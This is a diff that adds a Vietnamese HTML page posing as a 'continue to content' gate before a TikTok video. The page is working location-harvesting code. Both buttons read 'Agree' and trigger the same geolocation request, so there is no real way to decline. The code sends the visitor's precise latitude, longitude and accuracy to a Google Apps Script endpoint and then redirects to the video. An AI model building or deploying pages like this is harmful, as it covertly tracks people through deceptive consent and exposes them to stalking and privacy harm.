@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <meta name="theme-color" content="#111827">
+  <title>Tiếp tục đến nội dung</title>
+  <style>
+    * { box-sizing: border-box; }
+    html, body { min-height: 100%; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      padding: 20px;
+      font-family: Arial, Helvetica, sans-serif;
+      background:
+        radial-gradient(circle at top, #273449 0%, #111827 46%, #090d15 100%);
+      color: #fff;
+    }
+    .card {
+      width: 100%;
+      max-width: 430px;
+      padding: 24px 22px;
+      border: 1px solid rgba(255,255,255,.12);
+      border-radius: 22px;
+      background: rgba(17, 24, 39, .94);
+      box-shadow: 0 24px 70px rgba(0,0,0,.45);
+      text-align: center;
+    }
+    .demo-badge {
+      display: inline-block;
+      margin-bottom: 14px;
+      padding: 6px 11px;
+      border: 1px solid rgba(255,255,255,.18);
+      border-radius: 999px;
+      background: #374151;
+      color: #f9fafb;
+      font-size: 12px;
+      font-weight: 800;
+      letter-spacing: .08em;
+    }
+    .icon {
+      width: 64px;
+      height: 64px;
+      display: grid;
+      place-items: center;
+      margin: 0 auto 22px;
+      border-radius: 50%;
+      background: #1f2937;
+      font-size: 30px;
+    }
+    h1 {
+      margin: 0 0 12px;
+      font-size: 25px;
+      line-height: 1.25;
+    }
+    .intro {
+      margin: 0;
+      color: #d1d5db;
+      line-height: 1.6;
+      font-size: 15px;
+    }
+    .notice {
+      margin: 20px 0;
+      padding: 14px;
+      border: 1px solid rgba(255,255,255,.10);
+      border-radius: 14px;
+      background: #1f2937;
+      color: #d1d5db;
+      text-align: left;
+      font-size: 13px;
+      line-height: 1.55;
+    }
+    button {
+      width: 100%;
+      min-height: 50px;
+      padding: 13px 16px;
+      border-radius: 13px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: transform .12s ease, opacity .12s ease;
+    }
+    button:active { transform: scale(.985); }
+    button:disabled { cursor: wait; opacity: .65; }
+    #allowButton {
+      border: 0;
+      background: #22c55e;
+      color: #052e16;
+    }
+    #skipButton {
+      margin-top: 11px;
+      border: 0;
+      background: #22c55e;
+      color: #052e16;
+    }
+    #status {
+      min-height: 22px;
+      margin-top: 16px;
+      font-size: 14px;
+      line-height: 1.45;
+      color: #d1d5db;
+    }
+    .success { color: #86efac !important; }
+    .error { color: #fca5a5 !important; }
+    .small {
+      margin: 17px 0 0;
+      color: #9ca3af;
+      font-size: 12px;
+      line-height: 1.45;
+    }
+  </style>
+</head>
+<body>
+  <main class="card">
+<div class="icon" aria-hidden="true">📍</div>
+<button id="allowButton" type="button">Đồng ý</button>
+    <button id="skipButton" type="button">Đồng ý</button>
+
+    <div id="status" role="status" aria-live="polite"></div>
+</main>
+
+  <script>
+    const APPS_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbyqka-vHW6ShgE2QSMnMQD5NH_EFOL3S-Oda3EYU6e0ps3VZeUaOF-WUziFFYRW2WA6/exec';
+    const NEXT_URL = 'https://www.tiktok.com/@zhenx_vietpham/video/7660412187281870101';
+
+    const allowButton = document.getElementById("allowButton");
+    const skipButton = document.getElementById("skipButton");
+    const statusElement = document.getElementById("status");
+
+    function setStatus(message, type = "") {
+      statusElement.textContent = message;
+      statusElement.className = type;
+    }
+
+    function redirectToContent() {
+      window.location.replace(NEXT_URL);
+    }
+
+    function explainLocationError(error) {
+      allowButton.disabled = false;
+
+      if (error.code === 1) {
+        setStatus(
+          "Bạn đã từ chối quyền vị trí. Đang chuyển tiếp mà không gửi dữ liệu…",
+          "error"
+        );
+        window.setTimeout(redirectToContent, 900);
+        return;
+      }
+
+      const messages = {
+        2: "Thiết bị hiện không xác định được vị trí. Vui lòng thử lại.",
+        3: "Yêu cầu vị trí đã hết thời gian. Vui lòng thử lại."
+      };
+
+      setStatus(messages[error.code] || "Không lấy được vị trí.", "error");
+    }
+
+    async function submitPosition(position) {
+      const payload = new URLSearchParams({
+        latitude: String(position.coords.latitude),
+        longitude: String(position.coords.longitude),
+        accuracy: String(position.coords.accuracy)
+      });
+
+      try {
+        await fetch(APPS_SCRIPT_URL, {
+          method: "POST",
+          mode: "no-cors",
+          keepalive: true,
+          headers: {
+            "Content-Type": "application/x-www-form-urlencoded;charset=UTF-8"
+          },
+          body: payload.toString()
+        });
+
+        setStatus("Đã gửi vị trí. Đang chuyển đến nội dung…", "success");
+        redirectToContent();
+      } catch (error) {
+        allowButton.disabled = false;
+        setStatus("Không gửi được dữ liệu. Vui lòng thử lại hoặc tiếp tục không chia sẻ.", "error");
+      }
+    }
+
+    function requestLocation() {
+      if (!window.isSecureContext) {
+        setStatus("Trang phải được mở bằng HTTPS để dùng định vị.", "error");
+        return;
+      }
+
+      if (!navigator.geolocation) {
+        setStatus("Trình duyệt này không hỗ trợ định vị.", "error");
+        return;
+      }
+
+      allowButton.disabled = true;
+      skipButton.disabled = true;
+      setStatus("Đang chờ bạn cấp quyền vị trí…");
+
+      navigator.geolocation.getCurrentPosition(
+        submitPosition,
+        function (error) {
+          allowButton.disabled = false;
+          skipButton.disabled = false;
+          explainLocationError(error);
+        },
+        {
+          enableHighAccuracy: true,
+          timeout: 20000,
+          maximumAge: 0
+        }
+      );
+    }
+
+    allowButton.addEventListener("click", requestLocation);
+    skipButton.addEventListener("click", requestLocation);
+  </script>
+</body>
+</html>
